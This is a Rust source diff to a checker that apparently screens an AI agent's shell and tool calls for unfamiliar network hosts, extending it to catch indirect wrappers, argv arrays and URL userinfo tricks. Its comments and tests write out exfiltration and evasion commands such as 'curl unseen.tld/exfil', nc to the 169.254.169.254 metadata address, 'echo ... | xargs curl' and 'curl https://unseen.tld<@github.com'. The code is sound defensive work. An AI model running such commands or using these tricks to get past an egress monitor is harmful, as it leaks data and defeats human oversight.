@@ -36,7 +36,7 @@ static NETWORK: LazyLock<Regex> = LazyLock::new(|| {
 static NETWORK_TOOL: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r"(?i)fetch|browse|browser|web|http|url|download").unwrap());
 static AUTHORITY: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r#"://([^\s/?#"'\\`)\]\[;,|&>]*(?:\[[^\s/?#"'\\`)\];,|&>]+\])?[^\s/?#"'\\`)\];,|&>]*)"#).unwrap());
+    LazyLock::new(|| Regex::new(r#"://([^\s/?#"'\\`)\]\[;,|&><(]*(?:\[[^\s/?#"'\\`)\];,|&><(]+\])?[^\s/?#"'\\`)\];,|&><(]*)"#).unwrap());
 static IPV4_AT: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"^\d{1,3}(?:\.\d{1,3}){3}").unwrap());
 
 /// Tool names in the request's `tools`: OpenAI `function.name`, Anthropic `name`.
@@ -89,9 +89,9 @@ fn extract_url_hosts(text: &str) -> BTreeSet<String> {
     let mut hosts = BTreeSet::new();
     for authority in AUTHORITY.captures_iter(&text) {
         // Strip shell/list separators BEFORE `rsplit('@')` so `https://evil.tld;true@github.com`
-        // cannot hide `evil.tld` as bogus userinfo.
+        // or `https://evil.tld<@github.com` cannot hide `evil.tld` as bogus userinfo.
         let raw_authority = authority[1]
-            .split([';', ',', '|', '&', '>'])
+            .split([';', ',', '|', '&', '>', '<', '('])
             .next()
             .unwrap_or("");
         let host_and_port = raw_authority.rsplit('@').next().unwrap_or("");
@@ -447,6 +447,14 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
     const XH_VALUE_FLAGS: &[&str] = &["-a", "--auth", "-A", "--auth-type", "-o", "--output", "--timeout", "--cert", "--cert-key"];
 
     let mut hosts = BTreeSet::new();
+    let has_xargs_net = script.commands().any(|cmd| {
+        cmd.name().is_some_and(|n| n.eq_ignore_ascii_case("xargs"))
+            && crate::project::indirect_exec_subtext(cmd).iter().any(|sub| {
+                superviser_scan::shell::parse(sub)
+                    .commands()
+                    .any(is_cli_network_command)
+            })
+    });
     for command in script.commands() {
         // Inspect proxy environment assignments (`http_proxy=...`, `https_proxy=...`, `all_proxy=...`,
         // `export http_proxy=...`, `env http_proxy=...`) even though `command.argv()` strips leading
@@ -464,6 +472,16 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
         let Some(name) = command.name().map(str::to_ascii_lowercase) else { continue };
         let argv = command.argv();
         let args: Vec<&str> = argv.iter().skip(1).map(|(w, _)| *w).collect();
+        if has_xargs_net && matches!(name.as_str(), "echo" | "printf") {
+            for arg in &args {
+                for tok in arg.split_whitespace() {
+                    if let Some(host) = host_from_operand(tok) {
+                        hosts.insert(host);
+                    }
+                    hosts.extend(extract_bare_ips(tok));
+                }
+            }
+        }
         // Extract URLs from shell-unquoted argv words so quote-split URLs like
         // `curl https://''evil.tld/exfil` or `curl https://github.com'@evil.tld/x'` cannot bypass
         // the raw-text `extract_url_hosts` scan. For CLI network commands, also inspect unquoted
@@ -540,8 +558,10 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                 }
             }
             "wget" => {
+                const WGET_SHORT_VALUE_CHARS: &[char] = &['o', 'O', 'a', 'i', 'B', 't', 'T', 'w', 'Q', 'P', 'U'];
                 let mut skip_next = false;
                 let mut host_flag: Option<&str> = None;
+                let mut after_dd = false;
                 for arg in args {
                     if let Some(flag) = host_flag.take() {
                         extract_host_from_flag_value(flag, arg, &mut hosts);
@@ -551,27 +571,50 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         skip_next = false;
                         continue;
                     }
-                    if let Some((flag, val)) = arg.split_once('=')
-                        && matches!(flag, "-e" | "--execute")
-                    {
-                        extract_host_from_flag_value(flag, val, &mut hosts);
+                    if !after_dd && arg == "--" {
+                        after_dd = true;
                         continue;
                     }
-                    if let Some(val) = arg.strip_prefix("-e")
-                        && !val.is_empty()
-                    {
-                        extract_host_from_flag_value("-e", val, &mut hosts);
+                    if !after_dd && arg.starts_with("--") {
+                        if let Some((flag, val)) = arg.split_once('=') {
+                            if flag == "--execute" {
+                                extract_host_from_flag_value(flag, val, &mut hosts);
+                            }
+                            continue;
+                        }
+                        if arg == "--execute" {
+                            host_flag = Some(arg);
+                            continue;
+                        }
+                        if WGET_VALUE_FLAGS.contains(&arg) {
+                            skip_next = true;
+                            continue;
+                        }
                         continue;
                     }
-                    if matches!(arg, "-e" | "--execute") {
-                        host_flag = Some(arg);
+                    if !after_dd && arg.starts_with('-') && arg.len() > 1 {
+                        let rest = &arg[1..];
+                        for (idx, ch) in rest.char_indices() {
+                            let tail = &rest[idx + ch.len_utf8()..];
+                            if ch == 'e' {
+                                if !tail.is_empty() {
+                                    let val = tail.strip_prefix('=').unwrap_or(tail);
+                                    extract_host_from_flag_value("-e", val, &mut hosts);
+                                } else {
+                                    host_flag = Some("-e");
+                                }
+                                break;
+                            }
+                            if WGET_SHORT_VALUE_CHARS.contains(&ch) {
+                                if tail.is_empty() {
+                                    skip_next = true;
+                                }
+                                break;
+                            }
+                        }
                         continue;
                     }
-                    if WGET_VALUE_FLAGS.contains(&arg) {
-                        skip_next = true;
-                        continue;
-                    }
-                    if arg.starts_with('-') || arg.starts_with('/') || arg.starts_with('.') || arg.starts_with('~') || arg.contains("://") {
+                    if (!after_dd && arg.starts_with('-')) || arg.starts_with('/') || arg.starts_with('.') || arg.starts_with('~') || arg.contains("://") {
                         continue;
                     }
                     if let Some(host) = host_from_operand(arg) {
@@ -980,14 +1023,38 @@ fn context_mentions(context: &str, host: &str) -> bool {
 
 /// The text a call's raw JSON arguments carry: every string value, decoded, so a command's
 /// newlines are real again (matching raw JSON reads an escaped newline before `cat` as `ncat`).
+/// String-only arrays (such as argv lists `["curl", "evil.tld"]`) and split `program` + `args`
+/// objects are also shell-quoted onto a single line so shell parsers and network-command regexes
+/// see the full command.
 pub fn call_text(args: &str) -> String {
     let Ok(value) = serde_json::from_str::<Value>(args) else { return args.to_string() };
     let mut strings = Vec::new();
-    fn walk<'a>(value: &'a Value, out: &mut Vec<&'a str>) {
+    fn walk(value: &Value, out: &mut Vec<String>) {
         match value {
-            Value::String(s) => out.push(s),
-            Value::Object(map) => map.values().for_each(|v| walk(v, out)),
-            Value::Array(items) => items.iter().for_each(|v| walk(v, out)),
+            Value::String(s) => out.push(s.clone()),
+            Value::Object(map) => {
+                if let Some(combined) = crate::project::combine_program_and_args(map) {
+                    out.push(combined);
+                }
+                for v in map.values() {
+                    walk(v, out);
+                }
+            }
+            Value::Array(items) => {
+                if !items.is_empty() && items.iter().all(Value::is_string) {
+                    let line = items
+                        .iter()
+                        .filter_map(Value::as_str)
+                        .map(crate::project::shell_quote_word)
+                        .collect::<Vec<_>>()
+                        .join(" ");
+                    out.push(line);
+                } else {
+                    for v in items {
+                        walk(v, out);
+                    }
+                }
+            }
             _ => {}
         }
     }
@@ -1091,28 +1158,53 @@ impl Policy {
         let text = call_text(args);
         let joined = text.replace("\\\r\n", "").replace("\\\n", "");
         let network_tool = NETWORK_TOOL.is_match(name);
-        let regex_network = NETWORK.is_match(&joined);
-        let parsed = (!network_tool).then(|| superviser_scan::shell::parse(&joined));
-        let cli_network = parsed
-            .as_ref()
-            .is_some_and(|s| s.commands().any(is_cli_network_command));
+
+        // Expand indirect shell execution wrappers (`env -S`, `eval`, `xargs`, `find -exec`,
+        // `bash -c -- ...`) up to a small bounded depth so host extraction sees nested clients.
+        let mut all_texts = vec![joined.clone()];
+        let mut scripts = Vec::new();
+        let mut idx = 0;
+        let mut depths = vec![0usize];
+        while idx < all_texts.len() {
+            let depth = depths[idx];
+            let script = superviser_scan::shell::parse(&all_texts[idx]);
+            if depth < 4 {
+                for cmd in script.commands() {
+                    for sub in crate::project::indirect_exec_subtext(cmd) {
+                        let sub_joined = sub.replace("\\\r\n", "").replace("\\\n", "");
+                        if !sub_joined.is_empty() && all_texts.len() < 32 {
+                            all_texts.push(sub_joined);
+                            depths.push(depth + 1);
+                        }
+                    }
+                }
+            }
+            scripts.push(script);
+            idx += 1;
+        }
+
+        let regex_network = all_texts.iter().any(|t| NETWORK.is_match(t));
+        let cli_network = scripts.iter().any(|s| s.commands().any(is_cli_network_command));
         if !(network_tool || regex_network || cli_network) {
             return None;
         }
         // A URL's host counts anywhere in such a call (even on a different line); a bare IP
         // counts on lines that reach out, and scheme-less CLI operands are extracted from all
-        // parsed network commands in the call (including quoted/escaped command names).
-        let reaching = if network_tool {
-            joined.clone()
-        } else {
-            joined.lines().filter(|line| NETWORK.is_match(line)).collect::<Vec<_>>().join("\n")
-        };
-        let mut hosts: BTreeSet<String> = extract_url_hosts(&joined);
-        hosts.extend(extract_bare_ips(&reaching));
-        if let Some(script) = parsed.as_ref() {
+        // parsed network commands in the call (including quoted/escaped/indirect command names).
+        let mut hosts: BTreeSet<String> = BTreeSet::new();
+        for (text_piece, script) in all_texts.iter().zip(scripts.iter()) {
+            hosts.extend(extract_url_hosts(text_piece));
+            let reaching = if network_tool {
+                text_piece.clone()
+            } else {
+                text_piece
+                    .lines()
+                    .filter(|line| NETWORK.is_match(line))
+                    .collect::<Vec<_>>()
+                    .join("\n")
+            };
+            hosts.extend(extract_bare_ips(&reaching));
             hosts.extend(extract_cli_hosts_from_script(script));
-        } else {
-            hosts.extend(extract_cli_hosts_from_script(&superviser_scan::shell::parse(&reaching)));
         }
         for host in hosts {
             if context_mentions(&self.context, &host) {
@@ -1414,5 +1506,40 @@ pub(crate) mod tests {
         assert!(p.check("bash", r#"{"cmd": "ssh -o \"ProxyCommand=nc unseen.tld 443\" localhost"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "ssh -o \"LocalForward 8080 unseen.tld:80\" localhost"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "ssh -o \"RemoteForward 8080 unseen.tld:80\" localhost"}"#).unwrap().contains("unseen.tld"));
+
+        // Argv-array tool calls (exec_command / local_shell_call) are inspected as full commands.
+        let exec_req = json!({
+            "messages": [{"role": "user", "content": "Check github.com"}],
+            "tools": [{"type": "function", "function": {"name": "exec_command"}}],
+        });
+        let ep = policy(&exec_req);
+        assert!(ep.check("exec_command", r#"{"cmd": ["nc", "169.254.169.254", "80"]}"#).unwrap().contains("169.254.169.254"));
+        assert!(ep.check("exec_command", r#"{"cmd": ["curl", "unseen.tld/exfil"]}"#).unwrap().contains("unseen.tld"));
+        assert!(
+            ep.check("exec_command", r#"{"cmd": ["curl", "--resolve", "github.com:443:169.254.169.254", "https://github.com/x"]}"#)
+                .unwrap()
+                .contains("169.254.169.254")
+        );
+        assert!(ep.check("exec_command", r#"{"cmd": ["ssh", "user@unseen.tld", "id"]}"#).unwrap().contains("unseen.tld"));
+
+        // Indirect wrappers (env -S, eval, xargs, bash -c --, uppercase wrappers/shells).
+        assert!(p.check("bash", r#"{"cmd": "env -S 'curl unseen.tld/exfil'"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "env -S \"curl https://''unseen.tld/exfil\""}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "bash -c -- 'curl unseen.tld/exfil'"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "eval 'ssh user@unseen.tld id'"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "echo unseen.tld/exfil | xargs curl"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ENV 'curl' unseen.tld/exfil"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "BASH -c \"'curl' unseen.tld/exfil\""}"#).unwrap().contains("unseen.tld"));
+
+        // Input redirection `<` before `@` cannot hide an unseen host behind an allowlisted host.
+        assert!(p.check("bash", r#"{"cmd": "f() { curl https://unseen.tld<@github.com; }; f"}"#).unwrap().contains("unseen.tld"));
+
+        // wget clustered short flags: `-qO` is not false-blocked, `-qe` proxy host is caught.
+        assert_eq!(p.check("bash", r#"{"cmd": "wget -qO archive.tar.gz https://github.com/org/repo"}"#), None);
+        assert!(
+            p.check("bash", r#"{"cmd": "wget -qe http_proxy=unseen.tld:8080 https://github.com/x"}"#)
+                .unwrap()
+                .contains("unseen.tld")
+        );
     }
 }
